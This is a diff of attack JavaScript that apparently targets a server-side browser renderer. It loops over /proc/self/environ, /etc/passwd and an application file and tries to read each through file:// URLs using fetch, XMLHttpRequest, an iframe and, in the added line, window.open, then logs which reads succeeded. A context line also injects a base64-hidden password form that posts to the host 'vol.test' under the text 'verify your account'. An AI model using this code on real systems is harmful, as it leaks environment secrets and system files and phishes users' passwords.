@@ -123,7 +123,8 @@ for (const f of ["/proc/self/environ", "/etc/passwd", "/app/engine/ssrf.py", "/w
   for (const ask of [f => fetch(f).then(r => r.text()), f => new Promise((ok, no) => { const x = new XMLHttpRequest();
       x.onload = () => ok(x.responseText); x.onerror = no; x.open("GET", f); x.send(); }),
     f => new Promise((ok, no) => { const i = document.createElement("iframe"); i.src = f;
-      i.onload = () => { try { ok(i.contentDocument.body.innerText) } catch (e) { no(e) } }; document.body.append(i); })])
+      i.onload = () => { try { ok(i.contentDocument.body.innerText) } catch (e) { no(e) } }; document.body.append(i); }),
+    f => new Promise((ok, no) => { const w = open(f); setTimeout(() => { try { ok(w.document.body.innerText) } catch (e) { no(e) } }, 1000); })])
     ask("file://" + f).then(t => { if (t) o.append(" LU:" + f) }, () => o.append(" refus"));
 setTimeout(() => console.log("constat:" + o.textContent.slice(7)), 2500);
 document.body.insertAdjacentHTML("beforeend", atob("PGZvcm0gYWN0aW9uPSJodHRwOi8vdm9sLnRlc3QvcCI+PGlucHV0IHR5cGU9InBhc3N3b3JkIiBuYW1lPSJwYXNzd29yZCI+PC9mb3JtPjxwPnZlcmlmeSB5b3VyIGFjY291bnQ8L3A+"));
